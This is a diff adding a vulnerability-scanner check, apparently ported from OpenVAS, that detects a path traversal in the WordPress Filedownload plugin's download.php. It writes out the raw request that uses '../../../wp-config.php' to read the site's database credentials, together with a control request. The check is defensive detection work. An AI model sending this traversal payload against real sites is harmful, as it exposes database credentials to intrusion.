@@ -1,0 +1,91 @@
+# WordPress Filedownload plugin download.php path traversal (no CVE)
+#
+# wp-content/plugins/filedownload/download.php returns the file named by its path parameter, so a traversal reads
+# wp-config.php.
+#
+# Detection (QoD 75, non-intrusive: two GET requests), under the web root and the usual WordPress directories:
+#   1. ?path=../../../wp-config.php must answer with the file: DB_NAME plus DB_USER, DB_PASSWORD or DB_HOST.
+#   2. Control: the same request for a file that cannot exist must not return those constants.
+# The raw request is sent verbatim (HTTP/1.0). The file content is never copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_wordpress_49669.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.103258); improvement: nonexistent-file control.
+uid: a91d5c28-e407-4b3f-86a1-5d2f08c7b341
+name: "WordPress Filedownload plugin download.php path traversal"
+description: |
+  The Filedownload plugin for WordPress serves the file named by the path parameter of download.php without
+  restricting it to its download directory, so a traversal sequence reads wp-config.php, which holds the database
+  credentials.
+
+  The check requests download.php with path=../../../wp-config.php under the web root and the usual WordPress
+  directories and reports the plugin when the reply holds DB_NAME together with DB_USER, DB_PASSWORD or DB_HOST. The
+  same request for a file that cannot exist must not return them. The file content is not stored in the finding.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, filedownload, path-traversal, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://wordpress.org/plugins/"
+  # OpenVAS/Greenbone NASL 2011/gb_wordpress_49669.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-cfg
+    action: set_var
+    var_name: cfg
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp", "/blog"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/filedownload/download.php/?path=../../../wp-config.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: cfg
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "cfg.connected"
+    send: "GET {{dir}}/wp-content/plugins/filedownload/download.php/?path=../../../{{g.ctl}}.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(cfg.banner) == "string" { cfg.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = stridx(p, "DB_NAME") >= 0 && (stridx(p, "DB_USER") >= 0 || stridx(p, "DB_PASSWORD") >= 0 || stridx(p, "DB_HOST") >= 0);
+      let bad = stridx(c, "DB_NAME") >= 0;
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "WordPress Filedownload plugin download.php path traversal"
+        description: "download.php of the Filedownload plugin returned wp-config.php for a traversal in the path parameter, while the same request for a file that does not exist did not."
+        remediation: "Remove or update the Filedownload plugin."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/wp-content/plugins/filedownload/download.php/?path=../../../wp-config.php on port {{port}} returned the WordPress configuration constants"
+      stop: true
